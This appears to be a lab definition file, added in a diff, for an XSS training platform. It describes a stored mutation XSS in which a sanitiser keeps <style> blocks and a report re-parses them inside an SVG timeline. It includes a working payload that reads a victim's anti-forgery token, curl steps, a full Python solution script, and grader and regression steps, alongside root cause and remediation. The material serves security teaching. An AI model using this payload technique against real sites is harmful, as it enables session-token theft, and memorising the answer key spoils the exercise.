@@ -1,0 +1,256 @@
+id: rest-ins-postmortem-svg
+order: 64
+title: Postmortems in the reliability timeline
+category: rest-api
+technique: mutation
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: insane
+summary: Incident commanders write postmortems; the administrators' weekly reliability report draws resolved incidents on an SVG timeline.
+description: |
+  Anyone can open an **incident** through the REST API and becomes its **commander**. The commander writes the
+  **postmortem** in a rich-text editor and resolves the incident. Every week an administrator builds the
+  **reliability report**: resolved incidents and their postmortems on a timeline. Postmortems are sanitised when
+  they are saved.
+
+  This is a chain: become a commander, find where postmortems are stored and what the sanitiser keeps, and get the
+  postmortem into the next report.
+
+  **Objective:** read **Dana Whitfield**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Dana builds the weekly reliability report solves the lab; the solution script prints it.
+application:
+  feature: Incident postmortems and the weekly reliability report (Administration → Reliability)
+  route: /admin/reliability/[id]
+  method: POST /api/v2/incidents → PUT /api/v2/internal/incidents/:id/postmortem → POST /incidents/:id/resolve (page) → POST /admin/reliability
+vulnerable_input:
+  source: JSON body of the internal PUT /api/v2/internal/incidents/:id/postmortem
+  name: html (<style> content)
+output_context: 'Inside an inline <svg> timeline (foreign content: <style> text is parsed as markup)'
+sink: buildReliabilityHtml() in src/routes/status.js — <g class="note">${postmortem_html}</g> inside <svg>
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-436
+    name: Interpretation Conflict
+  - id: CWE-116
+    name: Improper Encoding or Escaping of Output
+learning_objectives:
+- See how one sanitised string parses differently in HTML and in SVG (foreign content).
+- Find a sanitiser setting that is safe in one context and not in another.
+- Chain public API, internal API and a page action into a second-order report.
+prerequisites:
+- Completed "Mutation XSS from a server/browser HTML parser differential".
+- Completed a Very Hard REST API lab.
+accounts:
+  attacker: alex.rivera
+  victim: dana.whitfield
+completion:
+  condition: A dialog opens while Dana views a reliability report at /admin/reliability/<id> (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: dana.whitfield
+  route_pattern: ^/admin/reliability/\d+$
+  victim_steps:
+  - login: victim
+  - goto: /admin/reliability
+  - clickAndWait: '#build-reliability-report'
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-ins-postmortem-svg). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "rest-ins-postmortem-svg", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/api/rest-workspace.js
+  - services/app/src/routes/status.js
+  region: lab:rest-ins-postmortem-svg
+  vulnerable: sanitize-html allows <style> (kept as raw text) for themeable postmortems; the report puts the stored HTML inside an SVG group.
+  secure: The postmortem uses the documented rich-text policy (no <style>); the report writes an encoded text summary in an SVG <text> element.
+  secure_reference: services/app/src/api/rest-workspace.js and services/app/src/routes/status.js (#region lab:rest-ins-postmortem-svg, secure branches)
+  data_flow:
+  - 'Way in: POST /api/v2/incidents makes you commander; /incidents/:id then shows the postmortem editor, which saves to /api/v2/internal/… (Link: </api/v2/internal/openapi.json>)'
+  - 'Source: PUT /api/v2/internal/incidents/:id/postmortem {"html": "<p>…</p><style><img src=x onerror=…></style>"}'
+  - 'Sanitiser: sanitize-html keeps <style> and its text unchanged (in HTML it is CSS, never markup)'
+  - 'Page step: POST /incidents/:id/resolve — resolved incidents enter the weekly report'
+  - 'Sink: POST /admin/reliability → <svg>…<g class="note"><style><img …></style></g></svg>; in SVG <style> is not raw text, so <img> breaks out as HTML and its onerror runs'
+  root_cause: |
+    The sanitiser decided what was safe for HTML, and the report reused the result inside SVG, where the same tokens
+    parse differently. Sanitised output is only safe in the context it was sanitised for.
+  remediation: |
+    Never allow <style> (or other raw-text elements) in user HTML; sanitise for the context the HTML is placed in,
+    or put text into SVG with <text> and encoding as the secure build does.
+hints:
+- Open an incident through the API, then open its page. What does the commander see, and where does it save?
+- Send the postmortem endpoint different tags and compare what comes back. One element is kept with its content untouched.
+- The report draws a timeline. Look at what element the postmortems end up inside, and how the HTML parser treats <style> there.
+solution:
+  payload: '<style><img src=x onerror=alert(document.querySelector(''meta[name=csrf-token]'').content)></style><p>Root cause: an expired certificate on the depot printer gateway.</p>'
+  walkthrough: |
+    1. **Way in.** Open an incident (you become its commander):
+       ```
+       curl -X POST http://localhost:8280/api/v2/incidents -H "Authorization: Bearer $KEY" \
+         -H "Content-Type: application/json" -d '{"title": "Label printing fails at the Porto depot", "component": "Carrier portal", "severity": "minor", "update": "<p>Investigating.</p>"}'
+       ```
+       → id `3`. `/incidents/3` shows the commander a postmortem editor that saves with
+       `PUT /api/v2/internal/incidents/3/postmortem`; its answers link `/api/v2/internal/openapi.json`, which says
+       resolved incidents and their postmortems make up the weekly reliability report.
+    2. Probe the sanitiser: `<script>`, handlers and `<svg>` are removed; `<style>` is kept with its text unchanged
+       (`<style><b>x</b></style>` comes back as it is). In an HTML page that text is CSS.
+    3. **Key API step.** Store the postmortem:
+       ```
+       curl -X PUT http://localhost:8280/api/v2/internal/incidents/3/postmortem -H "Authorization: Bearer $KEY" \
+         -H "Content-Type: application/json" -d '{"html": "<style><img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)></style><p>Root cause: an expired certificate on the depot printer gateway.</p>"}'
+       ```
+       The `<style>` comes first: an HTML-only element such as `<p>` before it would end the SVG early, and the
+       `<style>` would be raw text again.
+    4. **Page step.** On `/incidents/3`, select **Mark resolved**.
+    5. **Victim.** Run the victim simulation: Dana builds the reliability report. The timeline is an inline `<svg>`,
+       and inside SVG `<style>` is an ordinary element: `<img>` breaks out as HTML and the dialog shows Dana's
+       anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """Postmortems in the reliability timeline: solution script.
+
+    Chain: open an incident (you become its commander) -> write the postmortem through the internal API with a
+    <style> block -> mark the incident resolved on its page -> Dana builds the weekly reliability report, whose SVG
+    timeline re-parses the postmortem; the script in the victim's browser shows the victim's anti-forgery token."""
+    LAB = 'rest-ins-postmortem-svg'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Open an incident through the public API: its page then offers the commander the postmortem editor.')
+    status, _, body = alex.json('POST', '/api/v2/incidents', {'title': 'Label printing fails at the Porto depot', 'component': 'Carrier portal',
+                                                             'severity': 'minor', 'update': '<p>Investigating.</p>'})
+    incident = body['data']['id']
+    alex.page(f'/incidents/{incident}')
+    status, headers, _ = alex.get_json(f'/api/v2/internal/incidents/{incident}/postmortem')
+    print('  ', f'incident #{incident}; the editor saves to the internal API; Link:', headers['Link'])
+
+    step('2. The postmortem keeps a <style> block as it is: harmless in a page, markup inside an SVG.')
+    token_js = "document.querySelector('meta[name=csrf-token]').content"
+    # <style> first: an HTML-only element such as <p> before it would end the SVG early.
+    html = (f'<style><img src=x onerror=alert({token_js})></style>'
+            '<p>Root cause: an expired certificate on the depot printer gateway.</p>')
+    status, _, body = alex.json('PUT', f'/api/v2/internal/incidents/{incident}/postmortem', {'html': html})
+    print('  ', status, 'stored:', body['data']['html'])
+
+    step('3. Mark the incident resolved on its page: resolved incidents enter the weekly report.')
+    _, url = alex.form(f'/incidents/{incident}/resolve', {})
+    print('  ', url)
+
+    step('4. Dana builds the reliability report.')
+    hits = run_victim()
+    if hits:
+        print(f"Dana's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /dashboard
+  - api:
+      method: POST
+      path: /api/v2/incidents
+      json:
+        title: Label printing fails at the Porto depot
+        component: Carrier portal
+        severity: minor
+        update: <p>Investigating.</p>
+  - goto: /incidents/3
+  - api:
+      method: PUT
+      path: /api/v2/internal/incidents/3/postmortem
+      json:
+        html: '<style><img src=x onerror=alert(document.querySelector(''meta[name=csrf-token]'').content)></style><p>Root cause: an expired certificate on the depot printer gateway.</p>'
+  - post:
+      path: /incidents/3/resolve
+      form: {}
